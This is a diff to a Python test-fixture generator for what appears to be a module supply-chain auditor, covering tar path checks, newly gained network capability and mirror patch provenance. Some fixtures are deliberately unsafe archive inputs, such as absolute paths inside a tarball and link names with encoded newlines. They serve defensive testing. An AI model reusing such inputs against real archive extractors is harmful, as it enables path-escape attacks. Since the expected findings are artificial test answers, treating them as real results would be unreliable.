+                               write("fx_plain", "tarfile", tar_bytes(p, dict(base("fx_odd", "1.0.0"), **{long_name[len(p) + 1:]: "Hello.\n"})), p)],
+                  "expect_allowed": ["fx_plain@gnu tar-link:" + long_name[len(p) + 1:] + ".link",
+                                     "fx_plain@gnu tar-reader-disagree"], "ci": True})
+
+    # Distinct siblings and a deep PAX path must not create false clashes.
+    wide = {("dir/item%05d" % i): "" for i in range(2048)}
+    wide.update({"dir.name": "", "deep/" + "d/" * 1024 + "leaf": ""})
+    cases.append({"name": "wide and deep directories pass", "pass": True,
+                  "fixtures": [write("fx_wide", "1.0.0", tar_bytes("fx_wide-1.0.0", wide))], "ci": True})
 
     # 4. Committed binaries and blobs: an ELF, a shared object by extension,
     #    a large file, a base64 payload and a minified line.
@@ -188,6 +564,17 @@ def main(out):
                   "expect": ["fx_patch@1.0.1 cap-net", "fx_patch@1.0.1 new-cap-net", "fx_patch@1.0.1 new-cap-io",
                              "fx_patch@1.0.1 claim-io-undisclosed"],
                   "absent": ["fx_patch@1.0.0 cap-net"], "ci": True})
+
+    # 5b. What "the previous version" is: the highest one that sorts strictly
+    #     lower, and only a number's first nine digits count. 1.0.0-alpha
+    #     sorts like 1.0.0, which comes first, so 1.0.1 follows 1.0.0.
+    net = CLEAN_LIB + "\nuse std::net::TcpStream;\n"
+    ver = lambda name, version, lib=CLEAN_LIB: write(name, version, tar_bytes("%s-%s" % (name, version), base(name, version, lib)))
+    cases.append({"name": "the previous version",
+                  "fixtures": [ver("fx_digits", "0.0.1500000000"), ver("fx_digits", "0.0.200000000", net),
+                               ver("fx_alpha", "1.0.0"), ver("fx_alpha", "1.0.0-alpha", net), ver("fx_alpha", "1.0.1", net)],
+                  "expect": ["fx_digits@0.0.200000000 new-cap-net", "fx_alpha@1.0.1 new-cap-net"],
+                  "absent": ["fx_digits@0.0.1500000000 new-cap-net"], "ci": True})
 
     # 6. An undisclosed #[unconfined] in a crate claiming #![total], plus a
     #    second crate root with no total mark at all.
@@ -357,6 +744,16 @@ def main(out):
                              "fx_mirror_versions@1.0.1 claim-mirror-patch-missing",
                              "fx_mirror_versions@1.0.2 claim-mirror-patch-undeclared:MIRROR.patch"], "ci": True})
 
+    # 8e''. Without a strip_prefix nothing is under the prefix, so /MIRROR.patch
+    #       is not the patch the catalogue declares.
+    catalog["modules"]["fx_noprefix"] = {"mirror": True, "mirror_pin": "6" * 40,
+                                         "mirror_patch": {"1.0.0": "The doc comment in src/lib.rt is reworded."}}
+    f = base("fx_noprefix", "1.0.0")
+    f["MIRROR.patch"] = PATCH
+    cases.append({"name": "absolute names without a strip_prefix",
+                  "fixtures": [write("fx_noprefix", "1.0.0", tar_bytes("", f), "")],
+                  "expect": ["claim-mirror-patch-missing", "tar-outside-prefix:/MIRROR.patch", "tar-unsafe-path:/src/lib.rt"], "ci": True})
+
     # 8f. Mirrors that say what they are pass: a declared patch whose
     #     provenance differences are acknowledged, and an unmodified mirror
     #     identical to its pin. A blank mirror_patch entry counts as none.
@@ -447,12 +844,20 @@ def main(out):
         json.dump(catalog, fh, indent=2)
     with open(os.path.join(out, "allowlist.json"), "w") as fh:
         json.dump({"bcr_modules": [], "entries": [
+            {"module": "fx_escape", "version": "1.0.0", "finding": "tar-link:a?b",
+             "reason": "Fixture for the literal question mark only."},
+            {"module": "fx_escape", "version": "1.0.0", "finding": "tar-link:a%0Ab",
+             "reason": "Fixture for the literal percent sign only."},
             {"module": "fx_allowed", "version": "1.0.0", "finding": "cap-net",
              "reason": "fixture: an acknowledged capability is reported and passes"},
             {"module": "fx_mirror_patched", "version": "1.0.0", "finding": "provenance-differs:src/lib.rt",
              "reason": "fixture: the declared mirror overlay, as MIRROR.patch records it"},
             {"module": "fx_mirror_patched", "version": "1.0.0", "finding": "provenance-extra:MIRROR.patch",
-             "reason": "fixture: the overlay itself, shipped as the catalogue says"}]}, fh, indent=2)
+             "reason": "fixture: the overlay itself, shipped as the catalogue says"},
+            {"module": "fx_plain", "version": "gnu", "finding": "tar-link:" + long_name[len(p) + 1:] + ".link",
+             "reason": "fixture: a link with a long name and a long target, inside the module"},
+            {"module": "fx_plain", "version": "gnu", "finding": "tar-reader-disagree",
+             "reason": "fixture: rattle_tar doesn't know GNU tar's record of a long link target"}]}, fh, indent=2)
     with open(os.path.join(out, "cases.json"), "w") as fh:
         json.dump(cases, fh, indent=2)
     print("wrote %d cases to %s" % (len(cases), out))
